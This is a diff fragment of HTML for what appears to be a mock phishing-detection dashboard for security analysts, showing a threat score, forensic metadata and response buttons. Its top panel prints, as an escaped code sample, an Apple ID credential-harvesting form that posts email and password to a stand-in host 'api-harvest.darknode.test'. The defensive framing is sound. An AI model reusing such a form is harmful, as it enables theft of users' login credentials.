+<span class="font-label-sm text-[11px] font-bold text-slate-600 uppercase tracking-wider">Decompiled Target DOM Snippet</span>
+</div>
+<span class="font-code-sm text-[11px] font-semibold text-emerald-700">Extracted 248ms post-handshake</span>
+</div>
+<pre class="font-code-sm text-xs text-slate-800 bg-white border border-[#E6E0D6] rounded-lg overflow-x-auto p-space-sm leading-5 shadow-sm"><code>&lt;<span class="text-blue-700 font-semibold">form</span> <span class="text-purple-700">method</span>=<span class="text-emerald-700">"POST"</span> <span class="text-purple-700">action</span>=<span class="text-red-600 font-semibold">"https://api-harvest.darknode.test/collect"</span>&gt;
+  &lt;<span class="text-blue-700 font-semibold">input</span> <span class="text-purple-700">type</span>=<span class="text-emerald-700">"hidden"</span> <span class="text-purple-700">name</span>=<span class="text-emerald-700">"origin_site"</span> <span class="text-purple-700">value</span>=<span class="text-emerald-700">"apple_id_clone"</span>&gt;
+  &lt;<span class="text-blue-700 font-semibold">input</span> <span class="text-purple-700">type</span>=<span class="text-emerald-700">"email"</span> <span class="text-purple-700">id</span>=<span class="text-emerald-700">"acc_name"</span> <span class="text-purple-700">placeholder</span>=<span class="text-emerald-700">"Apple ID"</span> <span class="text-amber-700">required</span> /&gt;
+  &lt;<span class="text-blue-700 font-semibold">input</span> <span class="text-purple-700">type</span>=<span class="text-emerald-700">"password"</span> <span class="text-purple-700">id</span>=<span class="text-emerald-700">"acc_pwd"</span> <span class="text-purple-700">placeholder</span>=<span class="text-emerald-700">"Password"</span> <span class="text-amber-700">required</span> /&gt;
+  &lt;<span class="text-blue-700 font-semibold">button</span> <span class="text-purple-700">type</span>=<span class="text-emerald-700">"submit"</span> <span class="text-purple-700">class</span>=<span class="text-emerald-700">"button-action"</span>&gt;Unlock Account&lt;/<span class="text-blue-700 font-semibold">button</span>&gt;
+&lt;/<span class="text-blue-700 font-semibold">form</span>&gt;</code></pre>
+</div>
+</div>
+<!-- Right Column: Primary Threat Verdict HUD & Quick Actions (5 Cols) -->
+<div class="lg:col-span-5 space-y-space-md">
+<!-- Threat Assessment Verdict Card -->
+<div class="bg-white border border-[#E6E0D6] rounded-xl p-space-lg shadow-[0_4px_16px_rgba(0,0,0,0.05)] relative overflow-hidden">
+<!-- Ambient subtle warm/red glow -->
+<div class="absolute -right-16 -top-16 w-56 h-56 rounded-full bg-red-100/50 blur-3xl pointer-events-none"></div>
+<div class="absolute -left-16 -bottom-16 w-56 h-56 rounded-full bg-purple-100/40 blur-3xl pointer-events-none"></div>
+<div class="flex items-center justify-between pb-space-sm border-b border-[#F0EBE2]">
+<span class="font-label-sm text-[11px] font-bold text-slate-500 uppercase tracking-wider">Automated Threat Assessment</span>
+<span class="font-code-sm text-[11px] px-2 py-0.5 rounded font-bold bg-red-100 text-red-700 border border-red-200 flex items-center gap-1.5">
+<span class="w-1.5 h-1.5 rounded-full bg-red-600"></span>
+              CRITICAL RISK
+            </span>
+</div>
+<!-- Circular Gauge & Score Presentation -->
+<div class="flex flex-col sm:flex-row items-center gap-space-lg my-space-md">
+<!-- Inline SVG Gauge for Threat Score -->
+<div class="relative w-36 h-36 flex items-center justify-center flex-shrink-0">
+<svg class="w-full h-full transform -rotate-90" viewBox="0 0 120 120">
+<circle class="text-[#EAE4DA]" cx="60" cy="60" fill="transparent" r="50" stroke="currentColor" stroke-width="10"></circle>
+<circle class="text-red-600" cx="60" cy="60" fill="transparent" r="50" stroke="currentColor" stroke-dasharray="314.159" stroke-dashoffset="18.85" stroke-linecap="round" stroke-width="10"></circle>
+</svg>
+<div class="absolute flex flex-col items-center justify-center text-center">
+<span class="font-headline-md text-4xl font-extrabold text-red-600 leading-none tracking-tight">94</span>
+<span class="font-code-sm text-[10px] font-bold text-slate-400 mt-1">OUT OF 100</span>
+</div>
+</div>
+<div class="space-y-space-xs text-center sm:text-left min-w-0">
+<span class="font-label-sm text-[10px] text-red-700 uppercase font-bold tracking-wider">Threat Classification</span>
+<h3 class="font-headline-sm text-lg font-bold text-slate-900 leading-tight">Targeted Credential Harvesting &amp; Brand Impersonation</h3>
+<div class="pt-space-xs flex flex-wrap gap-space-xs justify-center sm:justify-start">
+<span class="font-code-sm text-[11px] font-semibold bg-purple-50 text-purple-700 border border-purple-200 px-2 py-0.5 rounded">
+                  ML CONFIDENCE: 98.4%
+                </span>
+<span class="font-code-sm text-[11px] font-semibold bg-blue-50 text-blue-700 border border-blue-200 px-2 py-0.5 rounded">
+                  TARGET: APPLE INC
+                </span>
+</div>
+</div>
+</div>
+<!-- Forensic Metadata Matrix -->
+<div class="bg-[#FAF8F5] border border-[#E6E0D6] rounded-lg p-space-md space-y-space-xs font-code-sm text-xs">
+<div class="flex justify-between py-1 border-b border-[#EAE4DA]">
+<span class="text-slate-500 font-medium">Analysis Fingerprint ID:</span>
+<span class="text-slate-900 font-bold">TR-2025-09827</span>
+</div>
+<div class="flex justify-between py-1 border-b border-[#EAE4DA]">
+<span class="text-slate-500 font-medium">Timestamp (UTC):</span>
+<span class="text-slate-800">2025-05-18 14:32:09 UTC</span>
+</div>
+<div class="flex justify-between py-1 border-b border-[#EAE4DA]">
+<span class="text-slate-500 font-medium">Impersonated Entity:</span>
+<span class="text-red-700 font-bold">Apple ID / iCloud Security</span>
+</div>
+<div class="flex justify-between py-1 border-b border-[#EAE4DA]">
+<span class="text-slate-500 font-medium">Firewall Propagation:</span>
+<span class="text-emerald-700 font-bold flex items-center gap-1">
+<span class="material-symbols-outlined text-xs">verified</span>
+                IOC Pushed to 14 SOC Gateways
+              </span>
+</div>
+<div class="flex justify-between py-1">
+<span class="text-slate-500 font-medium">Mitigation State:</span>
+<span class="text-red-700 font-bold">Active Threat Blocked</span>
+</div>
+</div>
+<!-- Quick Action Buttons -->
+<div class="grid grid-cols-2 gap-2 mt-space-md">
+<button class="flex items-center justify-center gap-space-xs bg-white hover:bg-[#FAF8F5] border border-[#E6E0D6] text-slate-800 px-space-sm py-2 rounded text-xs font-headline-sm font-semibold transition-colors shadow-sm" type="button">
+<span class="material-symbols-outlined text-sm text-slate-600">share</span>
+<span>Export STIX / MISP</span>
+</button>
+<button class="flex items-center justify-center gap-space-xs bg-red-600 hover:bg-red-700 text-white px-space-sm py-2 rounded text-xs font-headline-sm font-semibold transition-colors shadow-sm" type="button">
+<span class="material-symbols-outlined text-sm">shield</span>
+<span>Quarantine Domain</span>
+</button>
+<button class="flex items-center justify-center gap-space-xs bg-[#FAF8F5] hover:bg-[#EAE4DA] border border-[#E6E0D6] text-slate-700 px-space-sm py-2 rounded text-xs font-headline-sm font-semibold transition-colors" type="button">
+<span class="material-symbols-outlined text-sm text-slate-600">playlist_add_check</span>
+<span>Whitelist Entity</span>
+</button>
+<button class="flex items-center justify-center gap-space-xs bg-[#FAF8F5] hover:bg-[#EAE4DA] border border-[#E6E0D6] text-slate-700 px-space-sm py-2 rounded text-xs font-headline-sm font-semibold transition-colors" type="button">
+<span class="material-symbols-outlined text-sm text-slate-600">flag</span>
+<span>Mark False Positive</span>
+</button>
+</div>
+</div>
+<!-- Comparative Vision Telemetry Card -->
+<div class="bg-white border border-[#E6E0D6] rounded-xl p-space-md shadow-[0_2px_8px_rgba(0,0,0,0.03)] space-y-space-md">
+<div class="flex items-center justify-between">
+<span class="font-label-sm text-[11px] font-bold text-slate-600 uppercase tracking-wider">Visual Identity Diffing</span>
+<span class="font-code-sm text-xs font-bold text-purple-700">SSIM: 0.962 COMPLIANCE</span>
+</div>
+<div class="grid grid-cols-2 gap-space-sm">
+<div class="space-y-space-xs">
+<div class="w-full h-24 rounded bg-[#FAF8F5] border border-[#E6E0D6] overflow-hidden relative">
+<img class="w-full h-full object-cover" data-alt="Official legitimate Apple login portal graphic in high resolution corporate dark blue and gray styling with sharp corporate typography and authentic security badges" src="assets/genuine-baseline.png">
+<span class="absolute bottom-1 left-1 font-code-sm text-[9px] bg-emerald-600 text-white font-bold px-1.5 py-0.5 rounded shadow">GENUINE BASELINE</span>
+</div>
+<span class="font-code-sm text-[11px] text-slate-500 font-semibold block text-center">Apple Inc. Identity Cache</span>
+</div>
+<div class="space-y-space-xs">
+<div class="w-full h-24 rounded bg-[#FAF8F5] border border-[#E6E0D6] overflow-hidden relative">
+<img class="w-full h-full object-cover" data-alt="Intercepted spoofed login screen mimicking corporate single sign-on system with mismatched font sizing and illegitimate security lock insignia highlighted in red" src="assets/spoofed-clone.png">
+<span class="absolute bottom-1 left-1 font-code-sm text-[9px] bg-red-600 text-white font-bold px-1.5 py-0.5 rounded shadow">SPOOFED CLONE</span>
+</div>
+<span class="font-code-sm text-[11px] text-red-700 font-bold block text-center">apple-verification.test</span>
+</div>
+</div>
+<p class="font-body-sm text-xs text-slate-600">The computer vision submodule identified visual layout theft with high similarity in the primary logo anchor, button CSS geometry, and trademark iconography.</p>
+</div>
+</div>
+</div>
+<!-- Analyst Verdict Action Bar (Interactive SOC Operator Dock) -->
+<section class="sticky bottom-4 z-30 w-full bg-[#FEF2F2]/95 backdrop-blur-xl border border-red-200 rounded-xl p-space-md shadow-2xl">
+<div class="flex flex-col md:flex-row items-center justify-between gap-space-md">
+<div class="flex items-center gap-space-md">
+<div class="p-2.5 rounded-lg bg-red-600 text-white flex items-center justify-center shadow-sm">
+<span class="material-symbols-outlined text-xl">gpp_maybe</span>
+</div>
+<div class="flex flex-col">
+<span class="font-headline-sm text-base font-bold text-red-950">SOC Level-3 Escalation Recommended</span>
+<span class="font-body-sm text-xs text-red-800">Action will synchronize across all enterprise gateway proxies, DNS sinkholes, and perimeter firewalls.</span>
+</div>
+</div>
+<div class="flex flex-wrap items-center gap-space-sm w-full md:w-auto justify-end">
+<button class="flex-1 md:flex-initial flex items-center justify-center gap-space-xs bg-white hover:bg-[#FAF8F5] border border-red-300 text-red-900 px-space-md py-2.5 rounded-lg font-headline-sm text-xs font-semibold transition-colors shadow-sm" onclick="alert('Forensic JSON artifact bundle generated and downloaded.')" type="button">
+<span class="material-symbols-outlined text-sm">download</span>
+<span>Download Forensic JSON</span>
+</button>
+<button class="flex-1 md:flex-initial flex items-center justify-center gap-space-xs bg-purple-700 hover:bg-purple-800 text-white px-space-md py-2.5 rounded-lg font-headline-sm text-xs font-semibold transition-colors shadow-sm" onclick="alert('Automated playbook dispatched to SOAR cluster.')" type="button">
+<span class="material-symbols-outlined text-sm">bolt</span>
+<span>Push to SIEM/SOAR</span>
+</button>
+<button class="flex-1 md:flex-initial flex items-center justify-center gap-space-xs bg-red-600 hover:bg-red-700 text-white px-space-lg py-2.5 rounded-lg font-headline-sm text-xs font-bold transition-all shadow-md active:scale-95" onclick="confirmPhishingAction()" type="button">
+<span class="material-symbols-outlined text-sm">block</span>
+<span>Flag as Confirmed Phishing</span>
+</button>
+</div>
+</div>
+</section>
+</div>
+</div>
+</main></div>
+
+<script src="js/scanner-modes.js"></script><script src="js/engine.js"></script><script src="js/views.js"></script><script src="js/nav.js"></script><script src="js/actions.js"></script><script src="js/source.js"></script><script src="js/logo.js"></script><script src="js/layout.js"></script></body></html>
